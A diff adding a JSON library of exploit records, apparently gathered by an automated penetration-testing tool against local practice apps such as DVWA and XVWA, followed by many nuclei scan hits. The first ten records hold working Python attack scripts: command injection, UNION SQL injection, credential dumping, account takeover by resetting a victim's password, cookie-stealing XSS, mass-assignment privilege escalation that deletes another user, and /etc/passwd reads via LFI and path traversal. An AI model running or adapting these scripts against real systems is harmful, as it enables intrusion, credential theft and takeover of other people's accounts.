@@ -1,0 +1,389 @@
+[
+ {
+  "sig": "7294ba04c214",
+  "vuln_class": "cmdi",
+  "target_kind": "cmd-injection-post-auth",
+  "technique": "POST, login+user_token, security=low, param 'ip', cmd-inject ;id, parse uid=",
+  "code": "import requests, re\ns = requests.Session(); base = \"http://127.0.0.1:8080\"\ndef tok(p):\n    r = s.get(base+p, timeout=8)\n    m = re.search(r\"name=[\\x27\\x22]user_token[\\x27\\x22]\\s+value=[\\x27\\x22]([0-9a-f]+)[\\x27\\x22]\", r.text)\n    return m.group(1) if m else \"\"\ns.post(base+\"/login.php\", data={\"username\":\"admin\",\"password\":\"password\",\"Login\":\"Login\",\"user_token\":tok(\"/login.php\")}, timeout=8, allow_redirects=True)\ns.post(base+\"/security.php\", data={\"security\":\"low\",\"seclev_submit\":\"Submit\",\"user_token\":tok(\"/security.php\")}, timeout=8)\nr = s.post(base+\"/vulnerabilities/exec/\", data={\"ip\":\"127.0.0.1;id\",\"Submit\":\"Submit\"}, timeout=8)\nmm = re.search(r\"uid=\\d+\\([^)]*\\)\", r.text)\nprint(mm.group(0) if mm else r.text[:200])\n",
+  "artefact_kind": "os_cmd_output",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "40f3f488146d",
+  "vuln_class": "sqli",
+  "target_kind": "sqli-union-param",
+  "technique": "GET id param, login+user_token, security=low, UNION SELECT user(),version(), parse dump",
+  "code": "import requests, re\ns = requests.Session(); base = \"http://127.0.0.1:8080\"\ndef tok(p):\n    r = s.get(base+p, timeout=8)\n    m = re.search(r\"name=[\\x27\\x22]user_token[\\x27\\x22]\\s+value=[\\x27\\x22]([0-9a-f]+)[\\x27\\x22]\", r.text)\n    return m.group(1) if m else \"\"\ns.post(base+\"/login.php\", data={\"username\":\"admin\",\"password\":\"password\",\"Login\":\"Login\",\"user_token\":tok(\"/login.php\")}, timeout=8, allow_redirects=True)\ns.post(base+\"/security.php\", data={\"security\":\"low\",\"seclev_submit\":\"Submit\",\"user_token\":tok(\"/security.php\")}, timeout=8)\n# SQLi union: dump db version + user\npayload = \"1\\x27 UNION SELECT user(),version()-- -\"\nr = s.get(base+\"/vulnerabilities/sqli/\", params={\"id\":payload,\"Submit\":\"Submit\"}, timeout=8)\nrows = re.findall(r\"First name:\\s*([^<\\n]+)<br\\s*/?>\\s*Surname:\\s*([^<\\n]+)\", r.text)\nprint(\"ROWS:\", rows[:5])\nm = re.search(r\"\\d+\\.\\d+\\.\\d+[-\\w]*\", r.text)\nprint(\"DBVER:\", m.group(0) if m else \"none\")\n",
+  "artefact_kind": "sql_dump",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "a45d498c91c0",
+  "vuln_class": "idor-leak",
+  "target_kind": "debug-endpoint-leak",
+  "technique": "GET /users/v1/_debug, dump all users password (leaked_creds)",
+  "code": "import requests, re\nbase = \"http://127.0.0.1:5000\"\nr = requests.get(base+\"/users/v1/_debug\", timeout=8)\n# cetak kredensial bocor (artefak: >=2 password)\nimport json\nd = r.json()\nfor u in d.get(\"users\", [])[:5]:\n    print(json.dumps({\"username\":u.get(\"username\"),\"password\":u.get(\"password\"),\"email\":u.get(\"email\")}))\n",
+  "artefact_kind": "leaked_creds",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "4f73b3936496",
+  "vuln_class": "bola",
+  "target_kind": "rest-api-bola",
+  "technique": "register->login->PUT /users/v1/<victim>/password->login as victim->victim token (account takeover)",
+  "code": "import requests, json\nbase = \"http://127.0.0.1:5000\"\nvictim = \"name1\"\nrequests.post(base+\"/users/v1/register\", json={\"username\":\"atk_b\",\"password\":\"p\",\"email\":\"b@b.co\"}, timeout=8)\ntk = requests.post(base+\"/users/v1/login\", json={\"username\":\"atk_b\",\"password\":\"p\"}, timeout=8).json().get(\"auth_token\",\"\")\nr = requests.put(base+\"/users/v1/\"+victim+\"/password\", json={\"password\":\"pwned_by_atk\"}, headers={\"Authorization\":\"Bearer \"+tk}, timeout=8)\nvt = requests.post(base+\"/users/v1/login\", json={\"username\":victim,\"password\":\"pwned_by_atk\"}, timeout=8).json()\n# bukti takeover: token korban PENUH (artefak jwt_token) + status\nprint(\"PUT_other_user_password_status:\", r.status_code)\nprint(\"VICTIM_TAKEOVER_TOKEN:\", vt.get(\"auth_token\",\"none\"))\n",
+  "artefact_kind": "jwt_token",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "8c7faa24d0f7",
+  "vuln_class": "xss",
+  "target_kind": "xss-reflected",
+  "technique": "GET item param, inject <script>alert(document.cookie)</script>, payload echoed verbatim (sink not encoded)",
+  "code": "import requests\nbase = \"http://127.0.0.1:8086/xvwa/vulnerabilities/reflected_xss/\"\npayload = \"<script>alert(document.cookie)</script>\"\nr = requests.get(base, params={\"item\": payload}, timeout=8)\nif payload in r.text:\n    print(\"XSS_REFLECTED_UNSANITISED:\", payload, \"echoed verbatim in response\")\nelse:\n    print(\"not reflected raw\")\n",
+  "artefact_kind": "xss_reflected",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "12c851758c64",
+  "vuln_class": "graphql-leak",
+  "target_kind": "graphql-introspect",
+  "technique": "POST __schema introspection query, full schema types leaked (info disclosure)",
+  "code": "import requests, json\nurl = \"http://127.0.0.1:8085/graphql\"\nq = {\"query\":\"{__schema{types{name fields{name}}}}\"}\nr = requests.post(url, json=q, timeout=8)\nd = r.json()\ntypes = [t[\"name\"] for t in d.get(\"data\",{}).get(\"__schema\",{}).get(\"types\",[])]\nsens = [t for t in types if any(k in t.lower() for k in (\"user\",\"owner\",\"paste\",\"secret\",\"admin\"))]\nprint(\"GRAPHQL_INTROSPECTION_OPEN schema types leaked:\", len(types))\nprint(\"SENSITIVE_TYPES:\", sens[:8])\n",
+  "artefact_kind": "graphql_schema_leak",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "350008613277",
+  "vuln_class": "mass-assignment",
+  "target_kind": "mass-assign-register",
+  "technique": "register with extra field admin=true, login, get admin -> DELETE other user (privilege escalation)",
+  "code": "import requests, random\nbase = \"http://127.0.0.1:5000\"\nvic = \"victim%d\" % random.randint(10000,99999)\natk = \"ma%d\" % random.randint(10000,99999)\n# bikin korban dulu (user biasa)\nrequests.post(base+\"/users/v1/register\", json={\"username\":vic,\"password\":\"v\",\"email\":vic+\"@m.co\"}, timeout=8)\n# attacker register dgn mass-assign admin:true\nrequests.post(base+\"/users/v1/register\", json={\"username\":atk,\"password\":\"x\",\"email\":atk+\"@m.co\",\"admin\":True}, timeout=8)\ntk = requests.post(base+\"/users/v1/login\", json={\"username\":atk,\"password\":\"x\"}, timeout=8).json().get(\"auth_token\",\"\")\n# bukti: admin-only DELETE korban berhasil = mass-assign kasih privilege admin\nr = requests.delete(base+\"/users/v1/\"+vic, headers={\"Authorization\":\"Bearer \"+tk}, timeout=8)\nprint(\"MASS_ASSIGN admin-register -> admin DELETE status:\", r.status_code, r.text[:80])\nif r.status_code in (200,204):\n    print(\"MASS_ASSIGNMENT_CONFIRMED: non-admin got admin via register field admin=true (deleted another user)\")\n",
+  "artefact_kind": "mass_assignment",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "dd1f7e8b8057",
+  "vuln_class": "lfi",
+  "target_kind": "lfi-param",
+  "technique": "login+token+security low, GET fi/?page=/etc/passwd, leak /etc/passwd (local file inclusion)",
+  "code": "import requests, re\ns = requests.Session(); base = \"http://127.0.0.1:8080\"\ndef tok(p):\n    r = s.get(base+p, timeout=8); m = re.search(r\"name=[\\x27\\x22]user_token[\\x27\\x22]\\s+value=[\\x27\\x22]([0-9a-f]+)[\\x27\\x22]\", r.text); return m.group(1) if m else \"\"\ns.post(base+\"/login.php\", data={\"username\":\"admin\",\"password\":\"password\",\"Login\":\"Login\",\"user_token\":tok(\"/login.php\")}, timeout=8, allow_redirects=True)\ns.post(base+\"/security.php\", data={\"security\":\"low\",\"seclev_submit\":\"Submit\",\"user_token\":tok(\"/security.php\")}, timeout=8)\nr = s.get(base+\"/vulnerabilities/fi/\", params={\"page\":\"/etc/passwd\"}, timeout=8)\nm = re.search(r\"root:.*:0:0:\", r.text)\nprint(\"LFI /etc/passwd:\", m.group(0) if m else r.text[:120])\n",
+  "artefact_kind": "passwd_file",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "9230905e8b46",
+  "vuln_class": "ssti",
+  "target_kind": "ssti-param",
+  "technique": "GET name param, inject {{7*7}} -> Twig evaluates to 49 server-side (template injection, RCE-capable)",
+  "code": "import requests, re\nbase = \"http://127.0.0.1:8086/xvwa/vulnerabilities/ssti/\"\nr = requests.get(base, params={\"name\":\"{{7*7}}\",\"submit\":\"Submit Button\"}, timeout=8)\nbody = re.sub(r\"\\s+\", \" \", r.text)\nif \"Hello 49\" in body and \"{{7*7}}\" not in body:\n    print(\"SSTI_CONFIRMED: Twig template injection, {{7*7}} evaluated server-side to 49 (RCE-capable)\")\n    print(\"evidence: Hello 49\")\nelse:\n    print(\"no-eval\")\n",
+  "artefact_kind": "ssti",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "4ffbeb4cd7bc",
+  "vuln_class": "path-traversal",
+  "target_kind": "path-traversal-param",
+  "technique": "GET file param, ../../../etc/passwd -> leak /etc/passwd (path traversal)",
+  "code": "import requests, re\nbase = \"http://127.0.0.1:8086/xvwa/vulnerabilities/fi/\"\nfor p in [\"file\",\"page\"]:\n    r = requests.get(base, params={p:\"/etc/passwd\"}, timeout=8)\n    if re.search(r\"root:.*:0:0:\", r.text):\n        print(\"PATH_TRAVERSAL_CONFIRMED param=%s: /etc/passwd leaked (root:x:0:0:)\" % p); break\nelse:\n    print(\"no traversal\")\n",
+  "artefact_kind": "passwd_file",
+  "ts": "2026-12-15 18:25:16"
+ },
+ {
+  "sig": "21159714af1b",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:owasp-juice-shop-detect -> target runs/exposes: OWASP Juice Shop ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"owasp-juice-shop-detect\", \"kind\": \"recon\", \"tech\": \"OWASP Juice Shop\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "422cd00937d4",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:werkzeug-debugger-detect -> target runs/exposes: Werkzeug debugger console ({{BaseURL}}/console)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"werkzeug-debugger-detect\", \"kind\": \"recon\", \"tech\": \"Werkzeug debugger console\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:5000/console\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "8b34fc7c596e",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:tech-detect -> target runs/exposes: Wappalyzer Technology Detection ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"tech-detect\", \"kind\": \"recon\", \"tech\": \"Wappalyzer Technology Detection\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:5000\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "b84d0c602208",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "cmd-injection-post-auth",
+  "technique": "RECON nuclei:tech-detect -> target runs/exposes: Wappalyzer Technology Detection ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"tech-detect\", \"kind\": \"recon\", \"tech\": \"Wappalyzer Technology Detection\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8080\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "4dd06224c237",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "rest-api-jwt-bola",
+  "technique": "RECON nuclei:tech-detect -> target runs/exposes: Wappalyzer Technology Detection ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"tech-detect\", \"kind\": \"recon\", \"tech\": \"Wappalyzer Technology Detection\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8888\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "72a385d244c3",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:fingerprinthub-web-fingerprints -> target runs/exposes: FingerprintHub Technology Fingerprint ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"fingerprinthub-web-fingerprints\", \"kind\": \"recon\", \"tech\": \"FingerprintHub Technology Fingerprint\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "8adbc2365a93",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:apache-detect -> target runs/exposes: Apache Detection ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"apache-detect\", \"kind\": \"recon\", \"tech\": \"Apache Detection\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8086\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "f4cafabc7e7f",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:api-intercom -> target runs/exposes: Intercom API Test (https://api.intercom.io/users)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"api-intercom\", \"kind\": \"recon\", \"tech\": \"Intercom API Test\", \"method\": \"GET\", \"url\": \"https://api.intercom.io/users\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "c74a32706270",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:api-travisci -> target runs/exposes: Travis CI API Test (https://api.travis-ci.com/user)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"api-travisci\", \"kind\": \"recon\", \"tech\": \"Travis CI API Test\", \"method\": \"GET\", \"url\": \"https://api.travis-ci.com/user\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "c02bbd987148",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:twitter-archived-profile -> target runs/exposes: Twitter archived profile User Name Information - Detect (http://archive.org/wayback/available?url)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"twitter-archived-profile\", \"kind\": \"recon\", \"tech\": \"Twitter archived profile User Name Information - Detect\", \"method\": \"GET\", \"url\": \"http://archive.org/wayback/available?url=https://twitter.com/{{user}}\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "176ee931d6df",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:stackoverflow -> target runs/exposes: StackOverflow User Name Information - Detect (https://stackoverflow.com/users/filter?s)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"stackoverflow\", \"kind\": \"recon\", \"tech\": \"StackOverflow User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://stackoverflow.com/users/filter?search={{user}}\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "dcd6663a1183",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:younow -> target runs/exposes: YouNow User Name Information - Detect (https://www.younow.com/{{user}}/)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"younow\", \"kind\": \"recon\", \"tech\": \"YouNow User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://www.younow.com/{{user}}/\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "5c9e8b374949",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "rest-api",
+  "technique": "RECON nuclei:mastodon-api -> target runs/exposes: Mastodon-API User Name Information - Detect (https://mastodon.social/api/v2/search?q=)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"mastodon-api\", \"kind\": \"recon\", \"tech\": \"Mastodon-API User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://mastodon.social/api/v2/search?q={{user}}\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "2e1877615199",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:steemit -> target runs/exposes: Steemit User Name Information - Detect (https://steemit.com/@{{user}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"steemit\", \"kind\": \"recon\", \"tech\": \"Steemit User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://steemit.com/@{{user}}\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "a8df4906f2fc",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:monkeytype -> target runs/exposes: Monkeytype User Name Information - Detect (https://monkeytype.com/profile/{{user}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"monkeytype\", \"kind\": \"recon\", \"tech\": \"Monkeytype User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://monkeytype.com/profile/{{user}}\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "df073cf78836",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:topcoder -> target runs/exposes: Topcoder User Name Information - Detect (https://profiles.topcoder.com/{{user}}/)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"topcoder\", \"kind\": \"recon\", \"tech\": \"Topcoder User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://profiles.topcoder.com/{{user}}/\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "45a4c4d696eb",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "auth-login",
+  "technique": "RECON nuclei:fotka -> target runs/exposes: Fotka User Name Information - Detect (https://api.fotka.com/v2/user/dataStatic)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"fotka\", \"kind\": \"recon\", \"tech\": \"Fotka User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://api.fotka.com/v2/user/dataStatic?login={{user}}\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "2e28122a4ff0",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "rest-api",
+  "technique": "RECON nuclei:hudsonrock -> target runs/exposes: HudsonRock User Name Information - Detect (https://cavalier.hudsonrock.com/api/json)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"hudsonrock\", \"kind\": \"recon\", \"tech\": \"HudsonRock User Name Information - Detect\", \"method\": \"GET\", \"url\": \"https://cavalier.hudsonrock.com/api/json/v2/osint-tools/search-by-username?username={{user}}\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "610e37040732",
+  "vuln_class": "recon-info-leak",
+  "target_kind": "cmd-injection-post-auth",
+  "technique": "RECON nuclei:configuration-listing -> target runs/exposes: Sensitive Configuration Files Listing - Detect ({{BaseURL}}/config/)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"configuration-listing\", \"kind\": \"recon\", \"tech\": \"Sensitive Configuration Files Listing - Detect\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8080/config/\", \"severity\": \"medium\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "67558fee1b22",
+  "vuln_class": "recon-info-leak",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:prometheus-metrics -> target runs/exposes: Prometheus Metrics - Detect ({{BaseURL}}/metrics)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"prometheus-metrics\", \"kind\": \"recon\", \"tech\": \"Prometheus Metrics - Detect\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000/metrics\", \"severity\": \"medium\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "90337dd57c87",
+  "vuln_class": "recon-info-leak",
+  "target_kind": "cmd-injection-post-auth",
+  "technique": "RECON nuclei:readme-md -> target runs/exposes: README.md file disclosure ({{BaseURL}}/README.md)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"readme-md\", \"kind\": \"recon\", \"tech\": \"README.md file disclosure\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8080/README.md\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "6d67d75dab27",
+  "vuln_class": "recon-info-leak",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:openapi -> target runs/exposes: OpenAPI - Detect ({{BaseURL}}/openapi.json)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"openapi\", \"kind\": \"recon\", \"tech\": \"OpenAPI - Detect\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:5000/openapi.json\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "569b3f58dea9",
+  "vuln_class": "info-leak",
+  "target_kind": "generic-web",
+  "technique": "EXPLOIT nuclei:zenserp-api-key GET {{BaseURL}} matched (info-leak)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"zenserp-api-key\", \"kind\": \"exploit\", \"tech\": \"Zenserp Api Key\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000\", \"severity\": \"high\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_exploit",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "6275da50cbc8",
+  "vuln_class": "misconfig",
+  "target_kind": "cmd-injection-post-auth",
+  "technique": "EXPLOIT nuclei:dvwa-setup GET {{BaseURL}}/setup.php matched (misconfig)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"dvwa-setup\", \"kind\": \"exploit\", \"tech\": \"DVWA Exposed Setup Page\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8080/setup.php\", \"severity\": \"high\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_exploit",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "5d536ffec421",
+  "vuln_class": "cmdi",
+  "target_kind": "generic-web",
+  "technique": "EXPLOIT nuclei:salesforce-community-misconfig GET {{RootURL}}/s/ matched (cmdi)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"salesforce-community-misconfig\", \"kind\": \"exploit\", \"tech\": \"Salesforce Community Misconfiguration\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000/s/\", \"severity\": \"medium\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_exploit",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "6eaeddb69da3",
+  "vuln_class": "recon-info-leak",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:apache-server-status-localhost -> target runs/exposes: Server Status Disclosure ({{BaseURL}}/server-status)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"apache-server-status-localhost\", \"kind\": \"recon\", \"tech\": \"Server Status Disclosure\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:5000/server-status\", \"severity\": \"low\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "beee1e925c95",
+  "vuln_class": "recon-info-leak",
+  "target_kind": "rest-api-jwt-bola",
+  "technique": "RECON nuclei:apache-server-status-localhost -> target runs/exposes: Server Status Disclosure ({{BaseURL}}/server-status)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"apache-server-status-localhost\", \"kind\": \"recon\", \"tech\": \"Server Status Disclosure\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8888/server-status\", \"severity\": \"low\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "b1c272167605",
+  "vuln_class": "recon-info-leak",
+  "target_kind": "cmd-injection-post-auth",
+  "technique": "RECON nuclei:apache-server-status-localhost -> target runs/exposes: Server Status Disclosure ({{BaseURL}}/server-status)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"apache-server-status-localhost\", \"kind\": \"recon\", \"tech\": \"Server Status Disclosure\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8080/server-status\", \"severity\": \"low\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "d0349b8bc6af",
+  "vuln_class": "xss",
+  "target_kind": "lfi-param",
+  "technique": "EXPLOIT nuclei:CVE-2023-6970 GET {{BaseURL}}/wp-json/wp/v2/wprm_recipe?per_page=5 matched (xss)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"CVE-2023-6970\", \"kind\": \"exploit\", \"tech\": \"WP Recipe Maker <= 9.1.0 - Reflected XSS via Referer Header\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8086/wp-json/wp/v2/wprm_recipe?per_page=5\", \"severity\": \"medium\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_exploit",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "bb32bf2e0bd1",
+  "vuln_class": "nuclei-generic",
+  "target_kind": "generic-web",
+  "technique": "EXPLOIT nuclei:CVE-2009-4223 GET {{BaseURL}}/adm/krgourl.php?DOCUMENT_ROOT=http://{ matched (nuclei-generic)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"CVE-2009-4223\", \"kind\": \"exploit\", \"tech\": \"KR-Web <=1.1b2 - Remote File Inclusion\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000/adm/krgourl.php?DOCUMENT_ROOT=http://{{interactsh-url}}\", \"severity\": \"high\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_exploit",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "19c1394cd061",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:x-recruiting-header -> target runs/exposes: X-Recruiting Header ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"x-recruiting-header\", \"kind\": \"recon\", \"tech\": \"X-Recruiting Header\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "844f092b192e",
+  "vuln_class": "recon-fingerprint",
+  "target_kind": "generic-web",
+  "technique": "RECON nuclei:dir-listing -> target runs/exposes: Directory listing enabled ({{BaseURL}})",
+  "code": "{\"source\": \"nuclei\", \"id\": \"dir-listing\", \"kind\": \"recon\", \"tech\": \"Directory listing enabled\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:8086\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_recon",
+  "ts": "2026-12-15 19:03:44"
+ },
+ {
+  "sig": "cc41003fa5cb",
+  "vuln_class": "xss",
+  "target_kind": "generic-web",
+  "technique": "EXPLOIT nuclei:addeventlistener-detect GET {{BaseURL}} matched (xss)",
+  "code": "{\"source\": \"nuclei\", \"id\": \"addeventlistener-detect\", \"kind\": \"exploit\", \"tech\": \"Add DOM EventListener - Detection\", \"method\": \"GET\", \"url\": \"http://127.0.0.1:3000\", \"severity\": \"info\", \"matchers\": \"verified-hit\"}",
+  "artefact_kind": "nuclei_exploit",
+  "ts": "2026-12-15 19:03:44"
+ }
+]
